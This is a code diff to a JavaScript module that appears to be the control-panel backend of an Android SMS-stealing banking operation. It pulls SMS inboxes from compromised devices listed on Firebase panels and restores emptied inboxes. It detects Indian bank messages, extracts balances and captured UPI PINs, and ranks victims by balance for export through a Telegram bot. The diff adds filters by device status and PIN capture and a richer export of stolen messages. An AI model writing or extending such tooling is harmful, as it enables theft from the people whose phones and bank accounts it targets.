@@ -7,6 +7,7 @@ import {
   maxMoneyInText,
 } from './bankSms.mjs';
 import { tryRestoreInboxIfEmpty } from './messageRestore.mjs';
+import { buildExportText } from './searchRunner.mjs';
 
 const DEFAULT_PANEL_PARALLEL = 32;
 const DEVICE_BATCH = 6;
@@ -17,7 +18,32 @@ const MAX_ONLINE_PER_PANEL = Math.max(
 );
 const PANEL_ITEM_MS = Math.max(12_000, parseInt(process.env.BANKCONNECT_PANEL_MS || '22000', 10) || 22_000);
 const RESTORE_EMPTY_INBOX = process.env.BANKCONNECT_RESTORE !== '0';
-const DAYS = 30;
+const DEFAULT_SCAN_DAYS = 30;
+
+function devicePassesStatus(d, opts) {
+  if (!opts || opts.bothStatus) return true;
+  if (opts.online && !opts.offline) return d.status;
+  if (opts.offline && !opts.online) return !d.status;
+  return true;
+}
+
+function devicePassesPin(d, opts) {
+  if (!opts || opts.pinBoth) return true;
+  if (opts.pinOnly) return d.hasPin;
+  if (opts.noPinOnly) return !d.hasPin;
+  return true;
+}
+
+function pickDevicesToScan(devices, scanOpts) {
+  const filtered = devices.filter(d => devicePassesStatus(d, scanOpts) && devicePassesPin(d, scanOpts));
+  if (scanOpts?.bothStatus) {
+    const on = filtered.filter(d => d.status);
+    const off = filtered.filter(d => !d.status);
+    const half = Math.ceil(MAX_ONLINE_PER_PANEL / 2);
+    return [...on.slice(0, half), ...off.slice(0, half)].slice(0, MAX_ONLINE_PER_PANEL);
+  }
+  return filtered.slice(0, MAX_ONLINE_PER_PANEL);
+}
 
 const BANK_RULES = [
   { label: 'PNB', re: /PNB|PNBSMS|PNBANK|PUNJAB\s*NATIONAL/i },
@@ -120,9 +146,10 @@ function balanceFromSms(m) {
 
 const DEVICE_WORK_MS = 8_000;
 
-async function scanDeviceForConnectionInner(device, restoreStats) {
+async function scanDeviceForConnectionInner(device, restoreStats, scanOpts) {
+  const days = scanOpts?.days ?? DEFAULT_SCAN_DAYS;
   let data = await fetchDeviceMessages(device);
-  let { bankSms } = processBankMessages(data, DAYS);
+  let { bankSms } = processBankMessages(data, days);
   if (!bankSms.length && RESTORE_EMPTY_INBOX) {
     const keyN = data && typeof data === 'object' ? Object.keys(data).length : 0;
     if (keyN <= 8) {
@@ -132,41 +159,46 @@ async function scanDeviceForConnectionInner(device, restoreStats) {
         restoreStats.restored += r.restored;
         restoreStats.devices++;
         data = await fetchDeviceMessages(device);
-        bankSms = processBankMessages(data, DAYS).bankSms;
+        bankSms = processBankMessages(data, days).bankSms;
       }
     }
   }
   let best = null;
+  const bankSmsOut = [];
   for (const m of bankSms) {
-      const bank = detectBankLabel(m.sender, m.text) || senderShortcut(m.sender);
-      let balance = balanceFromSms(m);
-      if (balance <= 0) balance = maxMoneyInText(m.text);
-      if (balance <= 0 && !/avl\s*bal|credit|debit|credited|debited|neft|imps|rtgs/i.test(m.text)) continue;
-      if (!best || balance > best.balance) {
-        best = {
-          deviceId: device.id,
-          panelUrl: normalizeFirebaseUrl(device.panelUrl),
-          panelName: device.panelName || '',
-          phone: device.phone || '—',
-          status: device.status ? 'Online' : 'Offline',
-          bank,
-          balance,
-          sender: m.sender || '—',
-          time: formatSmsWhen(m.ts, m.time),
-          ts: m.ts || 0,
-          smsText: m.text,
-          hasPin: device.hasPin,
-          pinValue: device.pinValue || '',
-        };
-      }
+    const bank = detectBankLabel(m.sender, m.text) || senderShortcut(m.sender);
+    let balance = balanceFromSms(m);
+    if (balance <= 0) balance = maxMoneyInText(m.text);
+    if (balance <= 0 && !/avl\s*bal|credit|debit|credited|debited|neft|imps|rtgs/i.test(m.text))
+      continue;
+    bankSmsOut.push(m);
+    if (!best || balance > best.balance) {
+      best = {
+        deviceId: device.id,
+        panelUrl: normalizeFirebaseUrl(device.panelUrl),
+        panelName: device.panelName || '',
+        phone: device.phone || '—',
+        status: device.status ? 'Online' : 'Offline',
+        bank,
+        balance,
+        sender: m.sender || '—',
+        time: formatSmsWhen(m.ts, m.time),
+        ts: m.ts || 0,
+        smsText: m.text,
+        hasPin: device.hasPin,
+        pinValue: device.pinValue || '',
+        bankSms: bankSmsOut,
+      };
     }
+  }
+  if (best) best.bankSms = bankSmsOut;
   return best;
 }
 
-async function scanDeviceForConnection(device, restoreStats) {
+async function scanDeviceForConnection(device, restoreStats, scanOpts) {
   try {
     return await Promise.race([
-      scanDeviceForConnectionInner(device, restoreStats),
+      scanDeviceForConnectionInner(device, restoreStats, scanOpts),
       new Promise(resolve => setTimeout(() => resolve(null), DEVICE_WORK_MS)),
     ]);
   } catch {
@@ -241,6 +273,7 @@ export async function runBankConnectionsScan(panels, onProgress, opts = {}) {
   const maxRunMs = Math.max(8 * 60_000, (opts.maxMinutes ?? 22) * 60_000);
   const deadline = Date.now() + maxRunMs;
   const shouldStop = () => Date.now() > deadline || opts.shouldAbort?.() === true;
+  const scanOpts = opts.scanOpts || null;
 
   const t0 = Date.now();
   const connections = [];
@@ -264,13 +297,13 @@ export async function runBankConnectionsScan(panels, onProgress, opts = {}) {
         }
         const allOnline = devices.filter(d => d.status);
         onlineTotal += allOnline.length;
-        const online = allOnline.slice(0, MAX_ONLINE_PER_PANEL);
-        onlineSmsScanned += online.length;
+        const toScan = scanOpts ? pickDevicesToScan(devices, scanOpts) : allOnline.slice(0, MAX_ONLINE_PER_PANEL);
+        onlineSmsScanned += toScan.length;
 
-        for (let i = 0; i < online.length; i += DEVICE_BATCH) {
+        for (let i = 0; i < toScan.length; i += DEVICE_BATCH) {
           if (shouldStop()) break;
-          const chunk = online.slice(i, i + DEVICE_BATCH);
-          const rows = await Promise.all(chunk.map(d => scanDeviceForConnection(d, restoreStats)));
+          const chunk = toScan.slice(i, i + DEVICE_BATCH);
+          const rows = await Promise.all(chunk.map(d => scanDeviceForConnection(d, restoreStats, scanOpts)));
           for (const r of rows) {
             if (!r) continue;
             connections.push(r);
@@ -304,7 +337,7 @@ export async function runBankConnectionsScan(panels, onProgress, opts = {}) {
         }
       }
     },
-    Math.min(PANEL_ITEM_MS, 28_000)
+    Math.min(PANEL_ITEM_MS, 22_000)
   );
 
   const aborted = shouldStop();
@@ -410,37 +443,92 @@ export function buildConnectionsKeyboard(bankNames, byBank) {
   return Markup.inlineKeyboard(rows);
 }
 
-function fmtInr(n) {
-  if (!n || !Number.isFinite(n)) return '—';
-  return `₹${n.toLocaleString('en-IN', { maximumFractionDigits: 2 })}`;
+const EXPORT_TIER = { label: 'BANK CONNECTIONS (bada→chota)' };
+
+export function connectionsToExportRows(connections) {
+  return [...connections]
+    .map(c => ({
+      id: c.deviceId,
+      panelUrl: c.panelUrl,
+      phone: c.phone,
+      hasPin: c.hasPin,
+      pinValue: c.pinValue,
+      status: c.status === 'Online',
+      panelName: c.panelName,
+      bankSms:
+        c.bankSms?.length > 0
+          ? c.bankSms
+          : [
+              {
+                sender: c.sender,
+                text: c.smsText,
+                ts: c.ts,
+                time: c.time,
+                txnType: 'BANK',
+              },
+            ],
+      peakAmount: c.balance,
+      maxBalance: c.balance,
+    }))
+    .sort((a, b) => (b.peakAmount || 0) - (a.peakAmount || 0));
 }
 
-export function buildConnectionsTxt(records, title) {
-  const gen = new Date().toLocaleString('en-IN', { hour12: true, timeZone: 'Asia/Kolkata' });
-  const lines = [
-    `${title}`,
-    `Generated: ${gen}`,
-    `Records: ${records.length}`,
-    '',
-  ];
-  records.forEach((c, idx) => {
-    lines.push('─────────────────────');
-    if (records.length > 1) lines.push(`#${idx + 1}`);
-    lines.push(`Device: ${c.deviceId}`);
-    lines.push(`Status: ${c.status}`);
-    lines.push(`Balance: ${fmtInr(c.balance)}`);
-    lines.push(`Bank: ${c.bank}`);
-    lines.push(`Sender: ${c.sender}`);
-    lines.push(`Time: ${c.time}`);
-    lines.push(`FB: ${c.panelUrl}`);
-    if (c.phone && c.phone !== '—') lines.push(`Phone: ${c.phone}`);
-    if (c.hasPin && c.pinValue) lines.push(`UPI PIN: ${c.pinValue}`);
-    else if (c.hasPin) lines.push('UPI PIN: YES');
-    lines.push('');
-    lines.push(c.smsText);
-    lines.push('');
-  });
-  return lines.join('\n');
+export function buildConnectionsFullTxt(scan, filterOpts, sourceLabel, { withSummary = true } = {}) {
+  const opts = {
+    keywords: ['avl/bal', 'bank'],
+    bankOnly: true,
+    avlBal: true,
+    pinBoth: true,
+    online: true,
+    offline: false,
+    bothStatus: false,
+    days: DEFAULT_SCAN_DAYS,
+    ...filterOpts,
+  };
+  const rows = connectionsToExportRows(scan.connections || []);
+  const elapsedMs = Math.round((scan.stats?.elapsed || 0) * 1000);
+  const body = buildExportText(
+    rows,
+    opts,
+    EXPORT_TIER,
+    scan.stats?.panelsTotal || 0,
+    scan.stats?.panelsWithBank || 0,
+    elapsedMs,
+    scan.stats?.panelsProcessed ?? scan.stats?.panelsTotal ?? 0
+  );
+  if (!withSummary) return body;
+  const summary = buildConnectionsSummary(scan, sourceLabel);
+  return `${body}\n\n${'='.repeat(50)}\n\n${summary}`;
+}
+
+export function buildConnectionsTxt(records, title, scan, filterOpts) {
+  if (scan && filterOpts) {
+    const mini = {
+      ...scan,
+      connections: records,
+      stats: {
+        ...scan.stats,
+        connectionCount: records.length,
+      },
+    };
+    return buildConnectionsFullTxt(mini, filterOpts, title, { withSummary: false });
+  }
+  return buildConnectionsFullTxt(
+    { connections: records, stats: { panelsTotal: 0, panelsWithBank: 0, elapsed: 0, panelsProcessed: 0 } },
+    filterOpts || defaultBankConnectExportOpts(),
+    title,
+    { withSummary: false }
+  );
+}
+
+function defaultBankConnectExportOpts() {
+  return {
+    online: true,
+    offline: false,
+    bothStatus: false,
+    days: 30,
+    pinBoth: true,
+  };
 }
 
 export function filterConnectionsByBank(connections, bankName) {
